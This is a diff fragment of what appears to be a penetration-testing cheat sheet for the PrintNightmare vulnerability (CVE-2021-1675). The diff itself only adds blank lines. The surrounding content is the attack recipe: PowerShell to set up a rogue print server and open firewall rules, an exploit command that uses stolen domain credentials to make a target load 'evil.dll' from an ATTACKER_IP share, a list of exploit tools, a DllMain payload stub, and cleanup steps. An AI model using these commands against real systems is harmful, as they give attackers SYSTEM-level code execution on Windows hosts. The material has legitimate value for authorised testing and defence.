@@ -20,6 +20,7 @@ Get-PrinterPort | Select-Object Name, PrinterHostAddress
 `AddPrinterDriverEx` callable by non-admin users → Point and Print downloads drivers from attacker-controlled print server w/o privilege checks → DLLs loaded in SYSTEM context.
 
 **Setup rogue print server:**
+
 ```powershell
 $DriverUrl = "https://[driver-source]/LMUD1o40.cab"
 Invoke-WebRequest -Uri $DriverUrl -OutFile ".\LMUD1o40.cab"
@@ -32,6 +33,7 @@ Enable-NetFirewallRule -Group "@FirewallAPI.dll,-28502"
 ```
 
 **Trigger on target:**
+
 ```python
 python3 CVE-2021-1675.py 'DOMAIN/user:password@TARGET_IP' '\\ATTACKER_IP\share\evil.dll'
 # OR: connect to \\ATTACKER_IP\EvilPrinter
@@ -40,6 +42,7 @@ python3 CVE-2021-1675.py 'DOMAIN/user:password@TARGET_IP' '\\ATTACKER_IP\share\e
 Tools: `cube0x0/CVE-2021-1675`, `calebstewart/CVE-2021-1675`, Mimikatz `misc::printnightmare`.
 
 **DLL payload:**
+
 ```c
 BOOL WINAPI DllMain(HINSTANCE hinstDLL, DWORD fdwReason, LPVOID lpReserved) {
     if (fdwReason == DLL_PROCESS_ATTACH) {
@@ -51,6 +54,7 @@ BOOL WINAPI DllMain(HINSTANCE hinstDLL, DWORD fdwReason, LPVOID lpReserved) {
 ```
 
 **Cleanup:**
+
 ```powershell
 Disable-NetFirewallRule -Group "@FirewallAPI.dll,-28502"
 Remove-Printer -Name "EvilPrinter"
